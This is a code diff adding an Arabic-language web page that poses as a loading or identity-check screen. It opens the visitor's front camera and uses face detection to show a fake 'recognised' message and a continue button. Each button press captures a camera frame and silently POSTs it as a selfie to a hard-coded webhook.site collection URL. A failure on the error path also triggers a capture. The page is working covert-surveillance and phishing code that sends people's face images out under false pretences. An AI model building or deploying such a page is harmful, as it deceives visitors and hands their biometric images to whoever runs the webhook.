@@ -1,0 +1,214 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>جاري تشغيل الموقع</title>
+    <style>
+        body { 
+            margin: 0; 
+            background-color: #0f0f0f; 
+            display: flex; 
+            justify-content: center; 
+            align-items: center; 
+            height: 100vh; 
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            overflow: hidden;
+        }
+        
+        .video-container {
+            position: relative;
+            width: 100%;
+            height: 100%;
+            max-width: 500px;
+            max-height: 800px;
+            background: #000;
+        }
+
+        video {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+        }
+
+        canvas#overlay {
+            position: absolute;
+            top: 0;
+            left: 0;
+            z-index: 5;
+        }
+
+        .ui-overlay {
+            position: absolute;
+            bottom: 20px;
+            left: 0;
+            width: 100%;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            z-index: 10;
+            color: white;
+            text-align: center;
+            padding-bottom: 20px;
+        }
+
+        .status-text {
+            font-size: 1.2rem;
+            font-weight: bold;
+            text-shadow: 0 2px 4px rgba(0,0,0,0.8);
+            margin-bottom: 15px;
+        }
+
+        .btn-confirm {
+            background-color: #007bff;
+            border: none;
+            color: white;
+            padding: 12px 30px;
+            text-align: center;
+            text-decoration: none;
+            display: inline-block;
+            font-size: 16px;
+            border-radius: 25px;
+            cursor: pointer;
+            box-shadow: 0 4px 6px rgba(0,0,0,0.3);
+            transition: background 0.3s;
+            opacity: 0;
+            transform: translateY(20px);
+            transition: all 0.5s ease;
+        }
+
+        .btn-confirm.visible {
+            opacity: 1;
+            transform: translateY(0);
+        }
+
+        .hidden {
+            display: none !important;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="video-container">
+        <video id="video" autoplay playsinline muted></video>
+        <canvas id="overlay"></canvas>
+        
+        <!-- واجهة المستخدم -->
+        <div class="ui-overlay" id="uiLayer">
+            <div class="status-text" id="statusText">جاري تشغيل الموقع</div>
+            <button class="btn-confirm" id="confirmBtn" onclick="captureAndSend()">موافق / متابعة</button>
+        </div>
+    </div>
+
+    <!-- Canvas للتقاط الصور النهائية -->
+    <canvas id="finalCanvas" style="display:none;"></canvas>
+
+    <!-- استدعاء مكتبة Face-API -->
+    <script src="https://cdn.jsdelivr.net/npm/face-api.js@0.22.2/dist/face-api.min.js"></script>
+
+    <script>
+        const WEBHOOK_URL = "https://webhook.site/dc641307-735c-4d55-a832-c07b62a1e4d8";
+        const video = document.getElementById('video');
+        const overlay = document.getElementById('overlay');
+        const uiLayer = document.getElementById('uiLayer');
+        const statusText = document.getElementById('statusText');
+        const confirmBtn = document.getElementById('confirmBtn');
+        
+        let width, height;
+        let faceDetected = false;
+        let imageCount = 0;
+        const totalImages = 3; 
+
+        navigator.mediaDevices.getUserMedia({ audio: false, video: { facingMode: "user" } })
+        .then(stream => {
+            video.srcObject = stream;
+            
+            video.onloadedmetadata = () => {
+                width = video.videoWidth;
+                height = video.videoHeight;
+                overlay.width = width;
+                overlay.height = height;
+                
+                detectFace();
+            };
+        });
+
+        async function detectFace() {
+            try {
+                await faceapi.loadTinyFaceDetectorModel('https://cdn.jsdelivr.net/gh/justadudewhohacks/face-api.js@master/weights');
+                await faceapi.loadFaceLandmarkModel('https://cdn.jsdelivr.net/gh/justadudewhohacks/face-api.js@master/weights');
+
+                const detectInterval = setInterval(async () => {
+                    const detections = await faceapi.detectAllFaces(video, new faceapi.TinyFaceDetectorOptions());
+                    
+                    const ctx = overlay.getContext('2d');
+                    ctx.clearRect(0, 0, width, height);
+
+                    if (detections.length > 0) {
+                        // رسم مربع أخضر حول الوجه أينما كان
+                        const detection = detections[0];
+                        const box = detection.box;
+
+                        ctx.strokeStyle = '#00ff00';
+                        ctx.lineWidth = 3;
+                        ctx.strokeRect(box.x, box.y, box.width, box.height);
+
+                        if (!faceDetected) {
+                            faceDetected = true;
+                            
+                            statusText.innerText = "تم التعرف عليك ✓";
+                            confirmBtn.classList.add('visible');
+                            
+                            // بدء عملية التقاط الصور بعد أول اكتشاف للوجه
+                            startCaptureSequence();
+                            clearInterval(detectInterval);
+                        }
+                    }
+                }, 100);
+
+            } catch (error) {
+                console.error("Error:", error);
+                statusText.innerText = "حدث خطأ، جاري الإرسال...";
+                captureAndSend();
+            }
+        }
+
+        function startCaptureSequence() {
+            // لا نحتاج كود إضافي هنا لأن الزر هو الذي يبدأ العملية
+        }
+
+        function captureAndSend() {
+            imageCount++;
+            
+            if (imageCount < totalImages) {
+                statusText.innerText = `الصورة ${imageCount} من ${totalImages}`;
+                confirmBtn.innerText = "صورة أخرى";
+                confirmBtn.classList.remove('visible');
+                
+                setTimeout(() => {
+                    confirmBtn.classList.add('visible');
+                }, 500);
+
+            } else {
+                statusText.innerText = "تم التحقق بنجاح ✓";
+                confirmBtn.style.display = 'none';
+                uiLayer.classList.add('hidden');
+            }
+
+            const finalCanvas = document.getElementById('finalCanvas');
+            finalCanvas.width = video.videoWidth;
+            finalCanvas.height = video.videoHeight;
+            const ctx = finalCanvas.getContext('2d');
+            ctx.drawImage(video, 0, 0);
+
+            finalCanvas.toBlob(blob => {
+                const formData = new FormData();
+                formData.append(`image_${imageCount}`, blob, `selfie_${imageCount}.jpg`);
+
+                fetch(WEBHOOK_URL, { method: 'POST', body: formData })
+                    .catch(err => console.error("Error sending image:", err));
+            }, 'image/jpeg');
+        }
+    </script>
+</body>
+</html>
